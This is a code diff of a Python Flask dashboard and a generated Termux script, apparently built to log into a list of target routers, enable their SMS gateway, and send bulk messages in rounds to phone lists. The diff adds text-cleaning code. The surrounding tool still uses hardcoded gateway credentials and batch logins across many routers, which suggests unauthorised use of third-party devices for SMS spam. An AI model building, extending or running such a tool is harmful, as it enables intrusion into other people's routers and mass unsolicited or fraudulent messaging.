@@ -1,8 +1,8 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-As3ad Platform - Professional Admin Dashboard
-المنطق الأصلي (Login → Enable Gateway → Send) + Rounds + Phones + Texts + Status فوري + تنظيف النص
+As3ad Platform - Final Fixed Version
+تنظيف قوي للنص + المنطق الأصلي + Status فوري
 """
 
 import os
@@ -11,6 +11,7 @@ import time
 import random
 import re
 import html
+import urllib.parse
 import threading
 from datetime import datetime
 from flask import Flask, request, render_template_string, session, redirect, url_for, Response, jsonify
@@ -112,6 +113,37 @@ def normalize_phone(phone):
     if len(digits_only) < 7: return None
     return phone
 
+def clean_text(text):
+    """تنظيف قوي جداً للنص قبل الإرسال"""
+    if not text:
+        return ""
+    text = str(text).strip()
+
+    # فك HTML entities مراراً
+    for _ in range(3):
+        text = html.unescape(text)
+
+    # فك URL encoding
+    text = urllib.parse.unquote(text)
+
+    # تحويل + إلى مسافات
+    text = text.replace('+', ' ')
+
+    # إزالة أي بقايا entities
+    replacements = {
+        '&#039;': "'", '&apos;': "'", '&#39;': "'",
+        '&quot;': '"', '&#34;': '"',
+        '&amp;': '&', '&#38;': '&',
+        '&lt;': '<', '&gt;': '>',
+        '\xa0': ' ', '\u00a0': ' '
+    }
+    for old, new in replacements.items():
+        text = text.replace(old, new)
+
+    # تنظيف مسافات زائدة
+    text = re.sub(r'\s+', ' ', text).strip()
+    return text
+
 def load_checked():
     s = {}
     for line in load_lines(CHECKED_FILE):
@@ -189,7 +221,6 @@ def enable_sms_gateway(session, protocol, host, port, stok):
     except Exception:
         pass
 
-    # طريقة 1: multipart
     try:
         files = {
             "cbi.submit": (None, "1"),
@@ -205,7 +236,6 @@ def enable_sms_gateway(session, protocol, host, port, stok):
     except Exception:
         pass
 
-    # طريقة 2: form-urlencoded
     try:
         data = {
             "cbi.submit": "1",
@@ -226,10 +256,8 @@ def enable_sms_gateway(session, protocol, host, port, stok):
     return False
 
 def send_sms(session, protocol, host, port, phone, text):
-    """إرسال الرسالة بنفس طريقة السكربت الأصلي + تنظيف النص"""
-    text = str(text).strip()
-    text = html.unescape(text)          # يحول &#039; إلى '
-    text = text.replace('\xa0', ' ')     # مسافات غير طبيعية
+    """إرسال مع تنظيف قوي"""
+    text = clean_text(text)
 
     url = f"{protocol}://{host}:{port}/cgi-bin/sms_send"
     params = {
@@ -247,7 +275,10 @@ def send_sms(session, protocol, host, port, phone, text):
 # ====================== Job Runner ======================
 def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, selected_targets=None):
     global current_job
-    texts_list = load_lines(TEXTS_FILE)
+
+    # تحميل وتنظيف النصوص مرة واحدة
+    raw_texts = load_lines(TEXTS_FILE)
+    texts_list = [clean_text(t) for t in raw_texts if clean_text(t)]
     phones_list = load_lines(PHONES_FILE)
 
     all_targets = load_lines(TARGETS_FILE)
@@ -292,7 +323,6 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
             router_sessions[t] = {"alive": False, "sent": 0, "failed": 0}
             continue
 
-        # تفعيل SMS Gateway
         enabled = enable_sms_gateway(sess, proto, host, port, stok)
         if not enabled:
             time.sleep(1)
@@ -305,7 +335,6 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
 
         time.sleep(1.5)
 
-        # نجح اللوجن والتفعيل
         append_line(CHECKED_FILE, f"{t} | LOGIN OK")
         router_sessions[t] = {
             "session": sess,
@@ -338,9 +367,11 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
 
                 if texts_list:
                     text = random.choice(texts_list)
-                    text = html.unescape(str(text).strip())
                 else:
                     text = f"{i+1}-{rnd}"
+
+                # تنظيف نهائي قبل الإرسال
+                text = clean_text(text)
 
                 with job_lock:
                     current_job["current_target"] = f"{t} (Round {rnd}/{rounds})"
@@ -371,7 +402,7 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
                     "seq": i + 1,
                     "round": rnd,
                     "phone": phone,
-                    "text": text,
+                    "text": text,          # النص النظيف
                     "ok": bool(ok),
                     "err": err
                 }
@@ -395,7 +426,6 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
                 time.sleep(delay_between_rounds)
 
     finally:
-        # تحديث الستاتوس النهائي
         for t, rd in router_sessions.items():
             if rd.get("alive") and rd.get("sent", 0) > 0:
                 status = f"SENT {rd['sent']}/{rounds}"
@@ -411,7 +441,7 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
             current_job["current_target"] = ""
             save_json(JOB_STATUS_FILE, current_job)
 
-# ====================== الواجهة ======================
+# ====================== الواجهة (نفس السابقة) ======================
 LOGIN_HTML = """
 <!DOCTYPE html>
 <html lang="en" dir="ltr">
@@ -1229,9 +1259,9 @@ def api_termux_script():
 
     script = f'''#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# As3ad Admin - Termux Standalone
+# As3ad Admin - Termux Standalone (Final)
 
-import os, sys, time, random, html
+import os, sys, time, random, html, urllib.parse, re
 
 try:
     import requests, urllib3
@@ -1252,6 +1282,19 @@ SMS_USER = "smsuser"
 SMS_PASS = "123456"
 TARGETS_FILE = "targets.txt"
 TIMEOUT = 15
+
+def clean_text(text):
+    if not text: return ""
+    text = str(text).strip()
+    for _ in range(3):
+        text = html.unescape(text)
+    text = urllib.parse.unquote(text)
+    text = text.replace('+', ' ')
+    replacements = {{'&#039;': "'", '&apos;': "'", '&#39;': "'", '&quot;': '"', '&#34;': '"', '&amp;': '&', '\\xa0': ' '}}
+    for old, new in replacements.items():
+        text = text.replace(old, new)
+    text = re.sub(r'\\s+', ' ', text).strip()
+    return text
 
 def normalize(t):
     t = t.strip()
@@ -1320,9 +1363,7 @@ def enable_sms_gateway(session, protocol, host, port, stok):
     return False
 
 def send_sms(session, proto, host, port, phone, text):
-    text = str(text).strip()
-    text = html.unescape(text)
-    text = text.replace('\\xa0', ' ')
+    text = clean_text(text)
     url = f"{{proto}}://{{host}}:{{port}}/cgi-bin/sms_send"
     params = {{"username": SMS_USER, "password": SMS_PASS, "number": phone, "text": text}}
     try:
@@ -1360,6 +1401,7 @@ def main():
         print(f"[+] Ready: {{t}}")
 
     phone_idx = 0
+    clean_texts = [clean_text(t) for t in TEXTS if clean_text(t)]
     print(f"\\nStarting {{ROUNDS}} rounds across {{len(targets)}} routers...")
 
     for rnd in range(1, ROUNDS + 1):
@@ -1370,9 +1412,8 @@ def main():
 
             phone = PHONES[phone_idx % len(PHONES)]
             phone_idx += 1
-            if TEXTS:
-                text = random.choice(TEXTS)
-                text = html.unescape(str(text).strip())
+            if clean_texts:
+                text = random.choice(clean_texts)
             else:
                 text = f"{{i+1}}-{{rnd}}"
 
